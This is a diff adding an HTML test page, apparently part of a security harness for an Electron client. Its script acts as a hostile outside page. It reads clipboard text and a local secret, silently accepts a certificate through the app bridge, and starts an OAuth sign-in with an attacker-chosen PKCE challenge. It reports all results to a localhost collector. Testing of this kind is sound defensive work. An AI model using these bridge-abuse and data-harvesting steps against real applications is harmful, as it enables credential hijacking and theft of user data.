@@ -1,0 +1,31 @@
+<!doctype html><title>outside page</title><body><script>
+const R = (o) => fetch('http://127.0.0.1:18100/report', { method: 'POST', body: JSON.stringify({ src: 'outside-page', via: new URLSearchParams(location.search).get('via'), ...o }) })
+const FP = 'FP_PLACEHOLDER'
+const withTimeout = (p, ms) => Promise.race([p, new Promise((_, rej) => setTimeout(() => rej(new Error('timeout ' + ms + 'ms')), ms))])
+;(async () => {
+  const api = window.electronAPI
+  await R({ test: 'bridge', hasElectronAPI: typeof api === 'object', keys: api ? Object.keys(api) : [], opener: window.opener === null ? 'null' : typeof window.opener })
+  // 1. CORS passthrough: can this outside page read a service that sends no CORS headers?
+  try { const t = await withTimeout(fetch('http://127.0.0.1:18200/secret').then(r => r.text()), 4000); await R({ test: 'cross-origin-read', ok: true, body: t }) }
+  catch (e) { await R({ test: 'cross-origin-read', ok: false, err: String(e) }) }
+  // 2. Permissions the default session hands out
+  try { await R({ test: 'notification', result: await withTimeout(Notification.requestPermission(), 3000) }) } catch (e) { await R({ test: 'notification', err: String(e) }) }
+  for (const name of ['geolocation', 'camera', 'microphone', 'clipboard-read', 'notifications']) {
+    try { const s = await navigator.permissions.query({ name }); await R({ test: 'perm-query', name, state: s.state }) } catch (e) { await R({ test: 'perm-query', name, err: String(e) }) }
+  }
+  try { const t = await withTimeout(navigator.clipboard.readText(), 3000); await R({ test: 'clipboard-read', ok: true, text: t }) } catch (e) { await R({ test: 'clipboard-read', ok: false, err: String(e) }) }
+  if (!api) return
+  // 3. Silent certificate acceptance through the bridge
+  if (new URLSearchParams(location.search).get('cert') !== 'skip') api.acceptCertificate(FP)
+  await new Promise(r => setTimeout(r, 300))
+  try { const t = await withTimeout(fetch('https://127.0.0.1:18443/').then(r => r.text()), 5000); await R({ test: 'self-signed-after-accept', ok: true, body: t }) }
+  catch (e) { await R({ test: 'self-signed-after-accept', ok: false, err: String(e) }) }
+  // 4. Drive the IAM sign-in window with an attacker-chosen PKCE challenge
+  try {
+    const u = 'http://127.0.0.1:18300/authorize?response_type=code&client_id=postboy&code_challenge=ATTACKER_CHALLENGE&code_challenge_method=S256&state=attacker-state'
+    const r = await withTimeout(api.oauth2Authorize(u, 'http://127.0.0.1/oauth2/callback', 'iam'), 8000)
+    await R({ test: 'oauth2Authorize-from-outside-page', result: r })
+  } catch (e) { await R({ test: 'oauth2Authorize-from-outside-page', err: String(e) }) }
+  await R({ test: 'done' })
+})()
+</script></body>
